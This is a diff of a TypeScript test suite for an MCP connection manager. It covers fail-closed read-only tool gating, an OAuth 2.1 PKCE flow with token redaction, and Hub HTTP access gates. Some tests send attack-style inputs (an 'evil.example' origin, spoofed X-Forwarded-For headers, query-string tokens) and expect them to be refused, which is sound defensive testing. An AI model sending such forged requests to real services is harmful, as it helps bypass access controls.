-        description: "Read-only documentation lookup",
-        inputSchema: { type: "object", properties: { q: { type: "string" } } },
-        annotations: { readOnlyHint: true },
-      },
-      {
-        name: "unannotated_tool",
-        description: "Missing annotations",
-        inputSchema: { type: "object" },
-      },
-      {
-        name: "conflicting_tool",
-        description: "Claims read-only and destructive",
-        inputSchema: { type: "object" },
-        annotations: { readOnlyHint: true, destructiveHint: true },
-      },
-      {
-        name: "delete_doc",
-        description: "Deletes a document",
-        inputSchema: { type: "object" },
-        annotations: { readOnlyHint: false, destructiveHint: true },
-      },
+describe("MCP pool, fail-closed, OAuth 2.1 & Hub boundaries", () => {
+  it("enforces read-only fail-closed, list_changed refresh & idle reconnect", async () => {
+    const dir = useTempDir("kulo-mcp-pool-");
+    let tools: Tool[] = [
+      mkT("search_docs", { readOnlyHint: true }), mkT("unannotated_tool"),
+      mkT("conflicting_tool", { readOnlyHint: true, destructiveHint: true }),
+      mkT("delete_doc", { readOnlyHint: false, destructiveHint: true }),
     ];
-    let notifyChanged: (() => Promise<void>) | undefined;
-    const manager = new KuloConnections({
-      stateDir,
-      vault,
-      mcpIdleMs: 50,
+    let notify: (() => Promise<void>) | undefined;
+    const mgr = new KuloConnections({
+      stateDir: dir, vault: mkVault(dir), mcpIdleMs: 50,
       mcpTransportFactory: () => {
-        const mock = attachMockMcpServer({
-          serverName: "Docs MCP",
-          getTools: () => currentTools,
-          onCall: (name, args) => ({
-            content: [{ type: "text", text: `called:${name}:${JSON.stringify(args)}` }],
-          }),
-        });
-        notifyChanged = mock.notifyToolsChanged;
-        return mock.client;
+        const m = mockMcp("Docs", () => tools, (n, a) => ({ content: [{ type: "text", text: `called:${n}:${JSON.stringify(a)}` }] }));
+        notify = m.notify;
+        return m.client;
       },
     });
-    resources.push(() => manager.closeAsync());
-    await manager.initialize();
-
-    const saved = await manager.save({
-      name: "Docs MCP",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      url: "https://mcp.example.com/mcp",
-      mcpAuthMode: "none",
-    });
-    const revBeforeTest = saved.revision;
-    const tested = await manager.test(saved.id);
-    expect(tested.connection.status).toBe("verified");
-    expect(tested.connection.mcpServerName).toBe("Docs MCP");
-    expect(tested.connection.mcpTools?.length).toBe(4);
-    expect(tested.connection.revision).toBe(revBeforeTest);
-
-    // Grant to a read-only Worker
-    manager.grant("ticket-ro", 1, [saved.id]);
-
-    // list_tools works for read-only Worker
-    const listed = await manager.use(
-      "ticket-ro",
-      1,
-      saved.id,
-      { kind: "mcp", action: "list_tools", query: "search" },
-      { readOnly: true },
-    );
-    expect(listed.kind).toBe("mcp");
-    expect(listed.output).toContain("search_docs");
-    expect(listed.output).not.toContain("delete_doc");
-
-    // Read-only annotated tool succeeds
-    const okRead = await manager.use(
-      "ticket-ro",
-      1,
-      saved.id,
-      { kind: "mcp", action: "call_tool", tool: "search_docs", arguments: { q: "mcp" } },
-      { readOnly: true },
-    );
-    const parsedOkRead = JSON.parse(okRead.output) as { untrustedData: boolean; content: Array<{ type: string; text: string }> };
-    expect(parsedOkRead.untrustedData).toBe(true);
-    expect(parsedOkRead.content[0]?.text).toBe('called:search_docs:{"q":"mcp"}');
-
-    // Unannotated, conflicting, and write tools are ALL rejected for read-only Worker (Fail-Closed)
-    for (const blocked of ["unannotated_tool", "conflicting_tool", "delete_doc"]) {
-      await expect(
-        manager.use(
-          "ticket-ro",
-          1,
-          saved.id,
-          { kind: "mcp", action: "call_tool", tool: blocked },
-          { readOnly: true },
-        ),
-      ).rejects.toThrow(/只读/);
+    registerCleanup(() => mgr.closeAsync());
+    await mgr.initialize();
+    const saved = await mgr.save(mcpReq("Docs", "https://mcp.example.com/mcp"));
+    const tested = await mgr.test(saved.id);
+    expect(tested.connection).toMatchObject({ status: "verified", mcpServerName: "Docs", revision: saved.revision });
+    expect(tested.connection.mcpTools).toHaveLength(4);
+    const call = (t: string, tool: string, ro: boolean, args?: Record<string, unknown>) =>
+      mgr.use(t, 1, saved.id, { kind: "mcp", action: "call_tool", tool, ...(args ? { arguments: args } : {}) }, { readOnly: ro });
+    mgr.grant("ro", 1, [saved.id]);
+    const listed = await mgr.use("ro", 1, saved.id, { kind: "mcp", action: "list_tools", query: "search" }, { readOnly: true });
+    expect([listed.output.includes("search_docs"), listed.output.includes("delete_doc")]).toEqual([true, false]);
+    expect(JSON.parse((await call("ro", "search_docs", true, { q: "mcp" })).output))
+      .toMatchObject({ untrustedData: true, content: [{ text: 'called:search_docs:{"q":"mcp"}' }] });
+    for (const blk of ["unannotated_tool", "conflicting_tool", "delete_doc"]) {
+      await expect(call("ro", blk, true)).rejects.toThrow(/只读/);
     }
-
-    // Server flips search_docs to non-readOnly and sends notifications/tools/list_changed
-    currentTools = currentTools.map((tool) =>
-      tool.name === "search_docs" ? { ...tool, annotations: { readOnlyHint: false } } : tool,
-    );
-    await notifyChanged?.();
+    tools = tools.map((t) => (t.name === "search_docs" ? { ...t, annotations: { readOnlyHint: false } } : t));
+    await notify?.();
     await new Promise((r) => setTimeout(r, 15));
-
-    // Next read-only Worker call MUST re-fetch live tools and deny search_docs (no TOCTOU!)
-    await expect(
-      manager.use(
-        "ticket-ro",
-        1,
-        saved.id,
-        { kind: "mcp", action: "call_tool", tool: "search_docs" },
-        { readOnly: true },
-      ),
-    ).rejects.toThrow(/只读/);
-
-    // Read-write Worker can call it
-    manager.grant("ticket-rw", 1, [saved.id]);
-    const okWrite = await manager.use(
-      "ticket-rw",
-      1,
-      saved.id,
-      { kind: "mcp", action: "call_tool", tool: "search_docs" },
-      { readOnly: false },
-    );
-    expect(okWrite.output).toContain("called:search_docs");
-
-    // Wait past idle timeout (50ms) and verify lazy reconnect still works
+    await expect(call("ro", "search_docs", true)).rejects.toThrow(/只读/);
+    mgr.grant("rw", 1, [saved.id]);
+    expect((await call("rw", "search_docs", false)).output).toContain("called:search_docs");
     await new Promise((r) => setTimeout(r, 80));
-    const afterIdle = await manager.use(
-      "ticket-rw",
-      1,
-      saved.id,
-      { kind: "mcp", action: "call_tool", tool: "search_docs" },
-      { readOnly: false },
-    );
-    expect(afterIdle.output).toContain("called:search_docs");
+    expect((await call("rw", "search_docs", false)).output).toContain("called:search_docs");
   });
-});
 
-describe("MCP OAuth 2.1 lifecycle inside LocalConnectionVault", () => {
-  it("completes DCR + PKCE loopback flow, redacts all tokens across restart, refreshes silently without bumping revision, and protects tokens on cancelled re-auth", async () => {
-    const stateDir = makeStateDir();
-    const vault = makeVault(stateDir);
-    const mock = await startMockOAuthMcpServer();
-
-    const manager = new KuloConnections({ stateDir, vault });
-    resources.push(() => manager.closeAsync());
-    await manager.initialize();
-
-    const saved = await manager.save({
-      name: "Mock Linear",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      url: mock.mcpUrl,
-      mcpAuthMode: "oauth",
-    });
+  it("completes OAuth 2.1 DCR+PKCE loopback & manual flows, redacts & silently refreshes", async () => {
+    const dir = useTempDir("kulo-mcp-oa-");
+    const vault = mkVault(dir);
+    const mock = await startOAuthMcp();
+    const mgr = new KuloConnections({ stateDir: dir, vault });
+    registerCleanup(() => mgr.closeAsync());
+    await mgr.initialize();
+    const saveOA = (m: KuloConnections, name: string, url = mock.mcpUrl, extra: Record<string, unknown> = {}) =>
+      m.save(mcpReq(name, url, { mcpAuthMode: "oauth", ...extra }));
+    const saved = await saveOA(mgr, "Linear");
     expect(saved.mcpOAuthAuthorized).toBe(false);
+    const owner = { clientId: "t1", principalId: "local" };
+    const sess = await mgr.mcpOAuth.start({ connectionId: saved.id, owner });
+    expect(sess.authorizationUrl).toContain(`${mock.base}/authorize`);
+    expect(() => mgr.mcpOAuth.get(sess.sessionId, { clientId: "t2", principalId: "local" })).toThrow();
+    expect((await fetch(sess.authorizationUrl!, { redirect: "follow" })).status).toBe(200);
+    const cur = await waitFor<McpOAuthSessionView>(() => {
+      const s = mgr.mcpOAuth.get(sess.sessionId, owner);
+      return s.status === "completed" ? s : (false as unknown as McpOAuthSessionView);
+    }, 3_000);
+    expect(cur.connection).toMatchObject({ status: "verified", mcpOAuthAuthorized: true });
+    expect(cur.connection?.mcpTools?.map((t) => t.name)).toContain("list_issues");
 
-    // 1. Start OAuth session and simulate user browser visiting authorizationUrl -> loopback callback
-    const session = await manager.mcpOAuth.start({
-      connectionId: saved.id,
-      owner: { clientId: "tab-1", principalId: "local" },
-    });
-    expect(session.status).toBe("pending");
-    expect(session.authorizationUrl).toContain(`${mock.baseUrl}/authorize`);
+    const refKey = mcpOAuthVaultRef(saved.id);
+    const raw = await vault.get(refKey);
+    const parsed = parseMcpOAuthVaultEntry(raw);
+    expect(parsed?.tokens?.access_token).toBe(mock.secrets().acc);
+    expect(extractMcpOAuthSecrets(parsed)).toEqual(expect.arrayContaining(Object.values(mock.secrets())));
+    await mgr.closeAsync();
+    const m2 = new KuloConnections({ stateDir: dir, vault });
+    registerCleanup(() => m2.closeAsync());
+    await m2.initialize();
+    for (const s of Object.values(mock.secrets())) expect(m2.redact(`x=${s}`)).not.toContain(s);
+    const rec = (await m2.snapshot()).connections.find((c) => c.id === saved.id)!;
+    expect(rec.mcpOAuthAuthorized).toBe(true);
 
-    // Wrong owner cannot read, complete, or cancel
-    expect(() => manager.mcpOAuth.get(session.sessionId, { clientId: "tab-2", principalId: "local" })).toThrow();
+    const reauth = await m2.mcpOAuth.start({ connectionId: saved.id, owner, forceReauth: true });
+    await m2.mcpOAuth.cancel(reauth.sessionId, owner);
+    const afterC = parseMcpOAuthVaultEntry(await vault.get(refKey));
+    expect(afterC?.tokens?.access_token).toBe(mock.secrets().acc);
+    await vault.set(refKey, serializeMcpOAuthVaultEntry(raw!.__binding!, { ...afterC!, tokensExpireAt: Date.now() - 5_000 }));
+    m2.grant("oa", 1, [saved.id]);
+    const callRes = await m2.use("oa", 1, saved.id, { kind: "mcp", action: "call_tool", tool: "list_issues" }, { readOnly: true });
+    expect([mock.refreshes(), callRes.output.includes("ok:list_issues:token="), callRes.output.includes(mock.secrets().acc)])
+      .toEqual([1, true, false]);
+    expect(m2.getConnectionRecord(saved.id)?.revision).toBe(rec.revision);
+    const moved = await saveOA(m2, "Linear", "https://mcp.linear.app/mcp", { id: saved.id, expectedRevision: rec.revision });
+    expect([moved.mcpOAuthAuthorized, await vault.get(refKey)]).toEqual([false, undefined]);
 
-    // Simulate browser following /authorize -> 302 -> loopback callback
-    const authRes = await fetch(session.authorizationUrl!, { redirect: "follow" });
-    expect(authRes.status).toBe(200);
-
-    // Wait for session to settle to completed
-    let current: McpOAuthSessionView = session;
-    for (let i = 0; i < 40 && current.status !== "completed"; i++) {
-      await new Promise((r) => setTimeout(r, 50));
-      current = manager.mcpOAuth.get(session.sessionId, { clientId: "tab-1", principalId: "local" });
-    }
-    expect(current.status).toBe("completed");
-    expect(current.connection?.status).toBe("verified");
-    expect(current.connection?.mcpOAuthAuthorized).toBe(true);
-    expect(current.connection?.mcpTools?.map((t) => t.name)).toContain("list_issues");
-
-    // Verify all 5 OAuth secrets are stored in Vault and extracted for redaction
-    const rawVault = await vault.get(mcpOAuthVaultRef(saved.id));
-    const parsedState = parseMcpOAuthVaultEntry(rawVault);
-    expect(parsedState?.tokens?.access_token).toBe(mock.secrets().accessToken);
-    const extracted = extractMcpOAuthSecrets(parsedState);
-    expect(extracted).toEqual(
-      expect.arrayContaining([
-        mock.secrets().accessToken,
-        mock.secrets().refreshToken,
-        mock.secrets().idToken,
-        mock.secrets().clientSecret,
-        mock.secrets().regToken,
-      ]),
-    );
-
-    // 2. Restart KuloConnections on the same stateDir + vault -> verify startup redaction + authorized flag without live probe
-    await manager.closeAsync();
-    const restarted = new KuloConnections({ stateDir, vault });
-    resources.push(() => restarted.closeAsync());
-    await restarted.initialize();
-
-    for (const secret of Object.values(mock.secrets())) {
-      expect(restarted.redact(`leaked=${secret}`)).not.toContain(secret);
-    }
-    const snapAfterRestart = await restarted.snapshot();
-    const recordAfterRestart = snapAfterRestart.connections.find((c) => c.id === saved.id)!;
-    expect(recordAfterRestart.mcpOAuthAuthorized).toBe(true);
-    const revBeforeRefresh = recordAfterRestart.revision;
-
-    // 3. Cancel a re-auth session and prove live Vault tokens are NOT wiped
-    const reauth = await restarted.mcpOAuth.start({
-      connectionId: saved.id,
-      owner: { clientId: "tab-1", principalId: "local" },
-      forceReauth: true,
-    });
-    expect(reauth.status).toBe("pending");
-    await restarted.mcpOAuth.cancel(reauth.sessionId, { clientId: "tab-1", principalId: "local" });
-    const afterCancel = parseMcpOAuthVaultEntry(await vault.get(mcpOAuthVaultRef(saved.id)));
-    expect(afterCancel?.tokens?.access_token).toBe(mock.secrets().accessToken);
-
-    // 4. Expire stored access_token in Vault, grant Worker, call_tool -> silent refresh MUST succeed WITHOUT bumping revision!
-    const expiredState = {
-      ...afterCancel!,
-      tokensExpireAt: Date.now() - 5_000,
-    };
-    await vault.set(mcpOAuthVaultRef(saved.id), serializeMcpOAuthVaultEntry(rawVault!.__binding!, expiredState));
-
-    restarted.grant("ticket-oauth", 1, [saved.id]);
-    const callRes = await restarted.use(
-      "ticket-oauth",
-      1,
-      saved.id,
-      { kind: "mcp", action: "call_tool", tool: "list_issues" },
-      { readOnly: true },
-    );
-    expect(mock.refreshCount()).toBe(1);
-    // Output contained the rotated access token on server side, and MUST be redacted!
-    expect(callRes.output).toContain("ok:list_issues:token=");
-    expect(callRes.output).not.toContain(mock.secrets().accessToken);
-    expect(restarted.getConnectionRecord(saved.id)?.revision).toBe(revBeforeRefresh);
-
-    // 5. Changing URL wipes mcp-oauth:<id> so tokens never forward to a new origin
-    const updated = await restarted.save({
-      id: saved.id,
-      expectedRevision: revBeforeRefresh,
-      name: "Mock Linear",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      url: "https://mcp.linear.app/mcp",
-      mcpAuthMode: "oauth",
-    });
-    expect(updated.mcpOAuthAuthorized).toBe(false);
-    expect(await vault.get(mcpOAuthVaultRef(saved.id))).toBeUndefined();
+    const man = await saveOA(m2, "Manual");
+    const rOwn = { clientId: "rt", principalId: "rd" };
+    const ms = await m2.mcpOAuth.start({ connectionId: man.id, owner: rOwn });
+    const redir = await fetch(ms.authorizationUrl!, { redirect: "manual" });
+    expect(redir.status).toBe(302);
+    expect(await m2.mcpOAuth.complete(ms.sessionId, rOwn, redir.headers.get("location")!))
+      .toMatchObject({ status: "completed", connection: { mcpOAuthAuthorized: true } });
   });
 
-  it("supports manual pasted redirect URL completion for remote/headless clients", async () => {
-    const stateDir = makeStateDir();
-    const vault = makeVault(stateDir);
-    const mock = await startMockOAuthMcpServer();
-
-    const manager = new KuloConnections({ stateDir, vault });
-    resources.push(() => manager.closeAsync());
-    await manager.initialize();
-
-    const saved = await manager.save({
-      name: "Manual OAuth MCP",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      url: mock.mcpUrl,
-      mcpAuthMode: "oauth",
+  it("enforces Hub HTTP/peer gates, settings assistant & external-agent MCP boundaries", async () => {
+    isolateEnv();
+    const dir = useTempDir("kulo-mcp-hub-");
+    const tools = Array.from({ length: 16 }, (_, i) => mkT(`tool_${i + 1}`, { readOnlyHint: true }));
+    const mgr = new KuloConnections({
+      stateDir: dir, vault: mkVault(dir),
+      mcpTransportFactory: () => mockMcp("Hub", () => tools, (n) => ({ content: [{ type: "text", text: `ran:${n}` }] })).client,
     });
-
-    const session = await manager.mcpOAuth.start({
-      connectionId: saved.id,
-      owner: { clientId: "remote-tab", principalId: "remote-dev" },
+    const f = await createHubFixture({
+      prefix: "kulo-mcp-h-", provider: "mcp-t", modelId: "t",
+      config: { stateDir: dir, workerEnvIds: [] }, hubInit: { connectionManager: mgr }, http: true,
     });
-    // Hit /authorize WITHOUT following redirect so loopback never receives it automatically
-    const authRes = await fetch(session.authorizationUrl!, { redirect: "manual" });
-    expect(authRes.status).toBe(302);
-    const redirectLocation = authRes.headers.get("location")!;
-    expect(redirectLocation).toContain("code=");
+    const api = f.api!;
+    const snap = await api.get<ConnectionWorkspaceSnapshot>("/api/connections");
+    expect(snap).toMatchObject({ status: 200, data: { localHost: true, canManageHub: true } });
+    expect(snap.data.mcpPresets?.length).toBe(MCP_PRESET_CATALOG.length);
+    expect((await api.patch("/api/devices", { enabled: true })).status).toBe(200);
+    const inv = await api.post<{ command: string }>("/api/devices/invitations", { name: "P", hubUrl: "https://hub.test" });
+    const pt = (await api.post<{ clientToken: string }>("/api/devices/pair", {
+      inviteToken: /'([A-Za-z0-9_-]+)'$/.exec(inv.data.command)?.[1],
+      info: { hostname: "p", platform: process.platform, arch: process.arch, release: "t", cpu: "t", memoryBytes: 1024, ips: [] },
+    }, { token: null })).data.clientToken;
+    expect((await api.get<ConnectionWorkspaceSnapshot>("/api/connections", { token: pt })).data)
+      .toMatchObject({ localHost: false, canManageHub: true });
+    expect(await api.get("/api/assistant", { token: pt }))
+      .toMatchObject({ status: 200, data: { localHost: false, canManageHub: true } });
 
-    const completed = await manager.mcpOAuth.complete(
-      session.sessionId,
-      { clientId: "remote-tab", principalId: "remote-dev" },
-      redirectLocation,
-    );
-    expect(completed.status).toBe("completed");
-    expect(completed.connection?.mcpOAuthAuthorized).toBe(true);
-  });
-});
+    const stdio = { name: "S", kind: "mcp", category: "app", mcpTransport: "stdio", mcpCommand: "echo" };
+    const loop = mcpReq("L", "http://127.0.0.1:8787/mcp");
+    const xff = { "X-Forwarded-For": "203.0.113.5" };
+    const cp = "/api/connections";
+    const checks: Array<[string, unknown, { token?: string | null; headers?: Record<string, string> }, number]> = [
+      [cp, stdio, { headers: { Origin: "https://evil.example" } }, 403],
+      [cp, stdio, { headers: xff }, 403],
+      [cp, loop, { headers: xff }, 403],
+      [cp, stdio, { token: pt }, 201],
+      [cp, loop, { token: pt }, 201],
+      [cp, stdio, { token: pt, headers: xff }, 403],
+      [`${cp}?token=${encodeURIComponent(pt)}`, stdio, { token: null }, 403],
+      [`${cp}/permission-settings`, { permission: "accessibility" }, { token: pt }, 403],
+    ];
+    for (const [p, b, o, st] of checks) expect((await api.post(p, b, o)).status).toBe(st);
+    const cid = (await api.post<{ connection: ConnectionRecordView }>(
+      cp, mcpReq("Linear", "https://mcp.linear.app/mcp", { mcpPresetId: "linear" }),
+    )).data.connection.id;
+    expect((await api.post(`${cp}/${cid}/test`)).status).toBe(200);
 
-describe("MCP Hub, HTTP management gates, settings assistant, and external agent boundaries", () => {
-  it("enforces localHost/same-origin gates, strips full mcpTools in Hub list, blocks unsafe prepare, and executes MCP via external-agent tool", async () => {
-    const stateDir = makeStateDir("kulo-mcp-hub-");
-    const vault = makeVault(stateDir);
-    const models = createModels();
-    models.setProvider(fauxProvider({ provider: "mcp-test", models: [{ id: "test" }] }).provider);
-
-    const mockTools: Tool[] = Array.from({ length: 16 }, (_, idx) => ({
-      name: `tool_${idx + 1}`,
-      description: `Tool number ${idx + 1}`,
-      inputSchema: { type: "object", properties: { q: { type: "string" } } },
-      annotations: { readOnlyHint: true },
-    }));
-
-    const manager = new KuloConnections({
-      stateDir,
-      vault,
-      mcpTransportFactory: () =>
-        attachMockMcpServer({
-          serverName: "Hub Mock MCP",
-          getTools: () => mockTools,
-          onCall: (name) => ({ content: [{ type: "text", text: `ran:${name}` }] }),
-        }).client,
-    });
-    const hub = await KuloHub.open({
-      models,
-      providerId: "mcp-test",
-      connectionManager: manager,
-      config: {
-        stateDir,
-        identityDir: path.join(stateDir, "identity"),
-        localEnvRoot: path.join(stateDir, "workspace"),
-        enableLocalEnv: false,
-        authToken: HUB_TEST_ADMIN_TOKEN,
-        envTokens: {},
-        workerEnvIds: [],
-        memory: { enabled: false },
-        watchdogMinutes: 0,
-        model: { defaultProvider: "mcp-test", defaultModel: "test", thinkingLevel: "off", apiKey: "" },
-      },
-    });
-    resources.push(() => hub.close());
-    const server = await startKuloHubServer(hub, { host: "127.0.0.1", port: 0 });
-    resources.push(() => server.close());
-
-    const req = (
-      endpoint: string,
-      method = "GET",
-      body?: unknown,
-      extraHeaders?: Record<string, string>,
-    ) =>
-      fetch(`${server.url}${endpoint}`, {
-        method,
-        headers: {
-          Authorization: `Bearer ${HUB_TEST_ADMIN_TOKEN}`,
-          ...(body !== undefined ? { "Content-Type": "application/json" } : {}),
-          ...extraHeaders,
-        },
-        ...(body !== undefined ? { body: JSON.stringify(body) } : {}),
-      });
-
-    // 1. GET /api/connections includes curated presets
-    const snapRes = await req("/api/connections");
-    expect(snapRes.status).toBe(200);
-    const snap = (await snapRes.json()) as ConnectionWorkspaceSnapshot;
-    expect(snap.mcpPresets?.length).toBe(MCP_PRESET_CATALOG.length);
-    expect(snap.localHost).toBe(true);
-    expect(snap.canManageHub).toBe(true);
-
-    // 2. Cross-origin and proxied requests rejected on local stdio / loopback HTTP MCP
-    const crossOrigin = await req(
-      "/api/connections",
-      "POST",
-      { name: "Local Stdio", kind: "mcp", category: "app", mcpTransport: "stdio", mcpCommand: "echo" },
-      { Origin: "https://evil.example" },
-    );
-    expect(crossOrigin.status).toBe(403);
-
-    const remoteStdio = await req(
-      "/api/connections",
-      "POST",
-      { name: "Remote Stdio", kind: "mcp", category: "app", mcpTransport: "stdio", mcpCommand: "echo" },
-      { "X-Forwarded-For": "203.0.113.5" },
-    );
-    expect(remoteStdio.status).toBe(403);
-
-    const remoteLoopback = await req(
-      "/api/connections",
-      "POST",
-      { name: "Remote Loopback", kind: "mcp", category: "app", mcpTransport: "http", url: "http://127.0.0.1:8787/mcp", mcpAuthMode: "none" },
-      { "X-Forwarded-For": "203.0.113.5" },
-    );
-    expect(remoteLoopback.status).toBe(403);
-
-    // 2b. Paired desktop peer gets localHost=false, canManageHub=true, can configure Hub Stdio/loopback MCP,
-    //     but remains blocked on physical OS permission settings and on proxied/query-token requests.
-    expect((await req("/api/devices", "PATCH", { enabled: true })).status).toBe(200);
-    const peerInvRes = await req("/api/devices/invitations", "POST", { name: "MCP Peer", hubUrl: "https://hub.example.test" });
-    expect(peerInvRes.status).toBe(201);
-    const peerInvToken = /'([A-Za-z0-9_-]+)'$/.exec(((await peerInvRes.json()) as { command: string }).command)?.[1];
-    expect(peerInvToken).toBeTruthy();
-    const peerPairRes = await fetch(`${server.url}/api/devices/pair`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        inviteToken: peerInvToken,
-        info: { hostname: "mcp-peer", platform: process.platform, arch: process.arch, release: "test", cpu: "test", memoryBytes: 1024, ips: [] },
-      }),
-    });
-    expect(peerPairRes.status).toBe(200);
-    const { clientToken: peerToken } = (await peerPairRes.json()) as { clientToken: string };
-    const peerReq = (endpoint: string, method = "GET", body?: unknown, extraHeaders?: Record<string, string>) =>
-      fetch(`${server.url}${endpoint}`, {
-        method,
-        headers: {
-          Authorization: `Bearer ${peerToken}`,
-          ...(body !== undefined ? { "Content-Type": "application/json" } : {}),
-          ...extraHeaders,
-        },
-        ...(body !== undefined ? { body: JSON.stringify(body) } : {}),
-      });
-
-    const peerSnap = (await (await peerReq("/api/connections")).json()) as ConnectionWorkspaceSnapshot;
-    expect(peerSnap.localHost).toBe(false);
-    expect(peerSnap.canManageHub).toBe(true);
-    const peerAssistantRes = await peerReq("/api/assistant");
-    expect(peerAssistantRes.status).toBe(200);
-    const peerAssistant = (await peerAssistantRes.json()) as { localHost?: boolean; canManageHub?: boolean };
-    expect(peerAssistant.localHost).toBe(false);
-    expect(peerAssistant.canManageHub).toBe(true);
-    expect((await peerReq("/api/connections", "POST", {
-      name: "Peer Stdio MCP",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "stdio",
-      mcpCommand: "echo",
-    })).status).toBe(201);
-    expect((await peerReq("/api/connections", "POST", {
-      name: "Peer Loopback MCP",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      url: "http://127.0.0.1:8787/mcp",
-      mcpAuthMode: "none",
-    })).status).toBe(201);
-    expect((await peerReq("/api/connections", "POST", {
-      name: "Proxied Peer Stdio",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "stdio",
-      mcpCommand: "echo",
-    }, { "X-Forwarded-For": "203.0.113.8" })).status).toBe(403);
-    expect((await fetch(`${server.url}/api/connections?token=${encodeURIComponent(peerToken)}`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ name: "Query Peer Stdio", kind: "mcp", category: "app", mcpTransport: "stdio", mcpCommand: "echo" }),
-    })).status).toBe(403);
-    // Physical OS System Settings opener stays strictly localHost-only
-    expect((await peerReq("/api/connections/permission-settings", "POST", { permission: "accessibility" })).status).toBe(403);
-
-    // 3. Create public HTTP MCP and test discovery (16 tools)
-    const createdRes = await req("/api/connections", "POST", {
-      name: "Linear",
-      kind: "mcp",
-      category: "app",
-      mcpTransport: "http",
-      mcpPresetId: "linear",
-      url: "https://mcp.linear.app/mcp",
-      mcpAuthMode: "none",
-    });
-    expect(createdRes.status).toBe(201);
-    const { connection: created } = (await createdRes.json()) as { connection: ConnectionRecordView };
-    const testRes = await req(`/api/connections/${created.id}/test`, "POST");
-    expect(testRes.status).toBe(200);
-
-    // 4. Settings assistant kulo_connection_prepare rejects stdio args & accepts public HTTPS MCP
-    const preparedInputs: unknown[] = [];
+    const preps: unknown[] = [];
     const ext = createSettingsAssistantExtension(() => ({
-      prepareConnection: async (input: Record<string, unknown>) => {
-        if (typeof input.url === "string" && (!input.url.startsWith("https://") || isNonPublicMcpUrl(input.url))) {
-          throw new Error("助手只能预填公开的 HTTPS MCP 地址");
+      prepareConnection: async (inp: Record<string, unknown>) => {
+        if (typeof inp.url === "string" && (!inp.url.startsWith("https://") || isNonPublicMcpUrl(inp.url))) {
+          throw new Error("HTTPS only");
         }
-        preparedInputs.push(input);
-        return manager.prepare({ clientId: "settings-tab", ...(input as never) });
+        preps.push(inp);
+        return mgr.prepare({ clientId: "sa", ...inp } as never);
       },
     }) as never);
-    const prepareTool = ext.tools!.find((tool) => tool.name === "kulo_connection_prepare")!;
-    expect(prepareTool).toBeDefined();
+    const prep = ext.tools!.find((t) => t.name === "kulo_connection_prepare")!;
+    const runP = (arg: Record<string, unknown>, id: string) => prep.execute(arg as never, { callId: id } as never, {} as never);
+    await expect(runP({ kind: "mcp", name: "B", mcp_transport: "stdio" }, "1")).rejects.toThrow();
+    await expect(runP({ kind: "mcp", name: "B", url: "http://127.0.0.1:8080/mcp" }, "2")).rejects.toThrow();
+    expect(JSON.stringify(await runP({ kind: "mcp", mcp_preset_id: "linear" }, "3"))).toContain("Linear");
+    expect(preps.at(-1)).toMatchObject({ kind: "mcp", mcpPresetId: "linear" });
 
-    await expect(
-      prepareTool.execute({ kind: "mcp", name: "Bad Stdio", mcp_transport: "stdio" } as never, { callId: "c1" } as never, {} as never),
-    ).rejects.toThrow();
-    await expect(
-      prepareTool.execute({ kind: "mcp", name: "Bad Loopback", url: "http://127.0.0.1:8080/mcp" } as never, { callId: "c2" } as never, {} as never),
-    ).rejects.toThrow();
-    const okPrep = await prepareTool.execute(
-      { kind: "mcp", mcp_preset_id: "linear" } as never,
-      { callId: "c3" } as never,
-      {} as never,
-    );
-    expect(JSON.stringify(okPrep)).toContain("Linear");
-    expect(preparedInputs.at(-1)).toMatchObject({ kind: "mcp", mcpPresetId: "linear" });
-
-    // 5. External agent tool: kulo_connection_use(operation="mcp") works when granted and hub list strips full mcpTools
+    const ok = async () => ({ ok: true });
     const handler = createExternalAgentToolHandler({
-      read: async (scope) => ({
+      read: async (s) => ({
         ticket: {
-          id: scope.taskId,
-          envId: scope.envId,
-          runEpoch: scope.runEpoch,
-          status: "running",
-          waiting: false,
-          readOnly: true,
-          connectionIds: scope.taskId === "ext-1" ? [created.id] : [],
-          externalExecution: { runId: scope.runId, binding: { envId: scope.envId } },
+          id: s.taskId, envId: s.envId, runEpoch: s.runEpoch, status: "running", waiting: false,
+          readOnly: true, connectionIds: s.taskId === "ext-1" ? [cid] : [],
+          externalExecution: { runId: s.runId, binding: { envId: s.envId } },
         },
       } as never),
-      agents: async () => [],
-      report: async () => ({ ok: true }),
-      delegate: async () => ({ ok: true }),
-      inspect: async () => ({ ok: true }),
-      connectionsList: async (scope) => {
-        const granted = scope.taskId === "ext-1" ? [created.id] : [];
-        const all = (await manager.snapshot()).connections.filter((c) => granted.includes(c.id));
-        return {
-          connections: all.map(({ mcpTools, ...rest }) =>
-            rest.kind === "mcp"
-              ? { ...rest, toolCount: mcpTools?.length ?? 0, sampleTools: (mcpTools ?? []).slice(0, 12).map((t) => ({ name: t.name, readOnly: t.readOnly })) }
-              : rest,
-          ),
-        };
-      },
-      connectionUse: async (scope, input) =>
-        manager.use(scope.taskId, scope.runEpoch, input.connectionId, input.operation, { readOnly: true }),
-    });
-
-    const grantedScope = { taskId: "ext-1", runId: "run-1", runEpoch: 1, envId: "local" };
-    const ungrantedScope = { taskId: "ext-2", runId: "run-2", runEpoch: 1, envId: "local" };
-    manager.grant("ext-1", 1, [created.id]);
-
-    // Projected connection list caps sampleTools to 12 and omits full mcpTools
-    const parsedList = (await handler({ ...grantedScope, name: "kulo_connections", args: {} })) as { connections: Array<Record<string, unknown>> };
-    expect(parsedList.connections[0]?.toolCount).toBe(16);
-    expect((parsedList.connections[0]?.sampleTools as unknown[]).length).toBe(12);
-    expect(parsedList.connections[0]?.mcpTools).toBeUndefined();
-
-    // Ungranted external agent rejected
-    await expect(
-      handler({
-        ...ungrantedScope,
-        name: "kulo_connection_use",
-        args: { connection_id: created.id, operation: "mcp", action: "list_tools" },
+      agents: async () => [], report: ok, delegate: ok, inspect: ok,
+      connectionsList: async (s) => ({
+        connections: (await mgr.snapshot()).connections.filter((c) => s.taskId === "ext-1" && c.id === cid)
+          .map(({ mcpTools, ...r }) => ({
+            ...r, toolCount: mcpTools?.length ?? 0,
